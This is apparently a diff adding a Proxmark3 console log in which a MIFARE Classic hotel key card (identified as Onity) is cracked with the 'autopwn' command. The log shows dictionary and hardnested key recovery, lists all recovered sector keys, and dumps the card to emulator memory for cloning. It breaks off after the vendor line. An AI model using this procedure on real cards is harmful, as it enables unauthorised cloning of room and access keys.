@@ -1,0 +1,119 @@
+[+] loaded `/Users/cindersocket/.proxmark3/preferences.json`
+[+] execute command from commandline: hf mf autopwn --1k -s 0 -a -k FFFFFFFFFFFF --suffix capture29
+
+[+] Using UART port /dev/cu.usbmodem1101
+[+] Communicating with PM3 over USB-CDC
+[+] Max frame size: 624 bytes
+[+] Emulator memory: 8192 bytes
+[usb|script] pm3 --> hf mf autopwn --1k -s 0 -a -k FFFFFFFFFFFF --suffix capture29
+
+[=] MIFARE Classic EV1 card detected
+[+] loaded 13 user keys
+[+] loaded 64 hardcoded keys
+[=] Running strategy 1
+[=] Running strategy 2
+[+] Target sector   0 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   0 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   2 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   2 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   3 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   3 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   4 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   4 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   5 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   5 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   6 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   6 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   7 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   7 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   8 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   8 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   9 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   9 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  10 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  10 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  11 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  11 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  12 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  12 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  13 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  13 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  14 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  14 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  15 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  15 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  16 key type A -- found valid key [ 5C8FF9990DA2 ]
+[+] Target sector  16 key type B -- found valid key [ D01AFEEB890A ]
+[+] Target sector  17 key type A -- found valid key [ 75CCB59C9BED ]
+[+] Target sector  17 key type B -- found valid key [ 4B791BEA7BCC ]
+
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[=]          |         |                                                         | Expected to bruteforce    |
+[=]  Time    | #nonces | Activity                                                | #states                   | Estimated
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[=]        0 |       0 | Start using 16 threads and NEON SIMD core               |                           |               
+[=]        0 |       0 | Brute force benchmark: 1591 million (2^30.6) keys/s     |           140737488355328 |           25h 
+[=]        0 |       0 | Loaded 0 RAW / 351 LZ4 / 0 BZ2 in  303 ms               |           140737488355328 |           25h 
+[=]        0 |       0 | Using 239 precalculated bitflip state tables            |           140737488355328 |           25h 
+[=]        2 |     136 | Apply bit flip properties                               |              233474031616 |          2min 
+[=]        3 |     271 | Apply bit flip properties                               |               32675497984 |           21s 
+[=]        4 |     406 | Apply bit flip properties                               |               30728589312 |           19s 
+[=]        5 |     540 | Apply bit flip properties                               |               30728589312 |           19s 
+[=]        6 |     674 | Apply bit flip properties                               |               30728589312 |           19s 
+[=]        7 |     808 | Apply bit flip properties                               |               30728589312 |           19s 
+[=]        8 |     942 | Apply bit flip properties                               |               30728589312 |           19s 
+[=]        9 |    1077 | Apply bit flip properties                               |               30728589312 |           19s 
+[=]       10 |    1210 | Apply bit flip properties                               |               30728589312 |           19s 
+[=]       11 |    1344 | Apply bit flip properties                               |               30728589312 |           19s 
+[=]       12 |    1480 | Apply bit flip properties                               |               30728589312 |           19s 
+[=]       13 |    1606 | Apply Sum property. Sum(a0) = 144                       |                2889511168 |            2s 
+[=]       14 |    1740 | Apply bit flip properties                               |                2889511168 |            2s 
+[=]       15 |    1876 | Apply bit flip properties                               |                1613883904 |            1s 
+[=]       16 |    2009 | Apply bit flip properties                               |                 877216576 |            1s 
+[=]       17 |    2009 | (1. guess: Sum(a8) = 0)                                 |                 877216576 |            1s 
+[=]       17 |    2009 | Apply Sum(a8) and all bytes bitflip properties          |                 782765568 |            0s 
+[=]       17 |    2009 | Brute force completed. Key found:          8A19D40CF2B5 |                         0 |            0s 
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[+] Target sector   1 key type A -- found valid key [ 8A19D40CF2B5 ]
+[+] Target sector   1 key type B -- found valid key [ 8A19D40CF2B5 ]
+
+[+] -----+-----+--------------+---+--------------+----
+[+]  Sec | Blk | key A        |res| key B        |res
+[+] -----+-----+--------------+---+--------------+----
+[+]  000 | 003 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  001 | 007 | 8A19D40CF2B5 | H | 8A19D40CF2B5 | R 
+[+]  002 | 011 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  003 | 015 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  004 | 019 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  005 | 023 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  006 | 027 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  007 | 031 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  008 | 035 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  009 | 039 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  010 | 043 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  011 | 047 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  012 | 051 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  013 | 055 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  014 | 059 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  015 | 063 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  016 | 067 | 5C8FF9990DA2 | D | D01AFEEB890A | D ( * )
+[+]  017 | 071 | 75CCB59C9BED | D | 4B791BEA7BCC | D ( * )
+[+] -----+-----+--------------+---+--------------+----
+[=] --  D:Dictionary / S:darkSide / U:User / R:Reused / N:Nested  --
+[=] --  H:Hardnested / C:statiCnested / A:keyA                    --
+[=] ( * ) These sectors used for signature. Lays outside of user memory
+
+
+[+] Generating binary key file
+[+] Found keys have been dumped to `/Users/cindersocket/hf-mf-DB60FB70-key-capture29.bin`
+[=] --[ FFFFFFFFFFFF ]-- has been inserted for unknown keys where res is 0
+[=] Transferring keys to simulator memory ( ok )
+[=] Dumping card content to emulator memory (Cmd Error: 04 can occur)
+[+] Dumped 72 / 72 blocks ( ok )
+[=] downloading card content from emulator memory
+[+] Saved 1152 bytes to binary file `/Users/cindersocket/hf-mf-DB60FB70-dump-capture29.bin`
+[+] Saved to json file /Users/cindersocket/hf-mf-DB60FB70-dump-capture29.json
+[=] Autopwn execution time: 21.3s
+
+[=] --- Hotel key ----------------------------------------------
+[+] Vendor........... Onity
